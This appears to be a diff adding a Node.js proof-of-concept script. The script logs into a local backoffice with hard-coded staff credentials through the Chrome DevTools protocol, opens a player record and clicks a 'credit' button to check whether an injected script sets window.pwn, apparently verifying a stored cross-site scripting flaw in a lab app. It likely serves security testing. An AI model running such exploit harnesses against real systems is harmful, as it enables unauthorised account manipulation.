@@ -1,0 +1,24 @@
+const http=require('http');
+const get=u=>new Promise(r=>http.get(u,res=>{let d='';res.on('data',c=>d+=c);res.on('end',()=>r(JSON.parse(d)))}));
+(async()=>{
+ const tabs=await get('http://127.0.0.1:9333/json'); const t=tabs.find(x=>x.type==='page');
+ const ws=new WebSocket(t.webSocketDebuggerUrl); let id=0; const pend={};
+ const send=(m,p={})=>new Promise(r=>{const i=++id;pend[i]=r;ws.send(JSON.stringify({id:i,method:m,params:p}))});
+ ws.onmessage=e=>{const m=JSON.parse(e.data); if(m.id&&pend[m.id]) pend[m.id](m.result)};
+ await new Promise(r=>ws.onopen=r);
+ const ev=async x=>{const r=await send('Runtime.evaluate',{expression:x,awaitPromise:true,returnByValue:true}); return r.result&&r.result.value};
+ await send('Page.enable'); await send('Page.navigate',{url:'http://127.0.0.1:8765/backoffice'});
+ await new Promise(r=>setTimeout(r,2000));
+ await ev(`(async()=>{document.getElementById('lu').value='fin1';document.getElementById('lp').value='correct-horse-battery';document.querySelector('#lgo').click();})()`);
+ await new Promise(r=>setTimeout(r,2500));
+ console.log('token present:',await ev(`!!sessionStorage.getItem('staff_token')`));
+ const pid=process.argv[2];
+ await ev(`openPlayer('${pid}')`);
+ await new Promise(r=>setTimeout(r,2000));
+ console.log('button onclick attr:',await ev(`[...document.querySelectorAll('button')].filter(b=>(b.getAttribute('onclick')||'').startsWith('credit')).map(b=>b.getAttribute('onclick'))[0]`));
+ console.log('pwn before click:',await ev(`window.pwn`));
+ await ev(`[...document.querySelectorAll('button')].filter(b=>(b.getAttribute('onclick')||'').startsWith('credit'))[0].click()`);
+ await new Promise(r=>setTimeout(r,500));
+ console.log('pwn after click:',await ev(`window.pwn`));
+ ws.close(); process.exit(0);
+})();
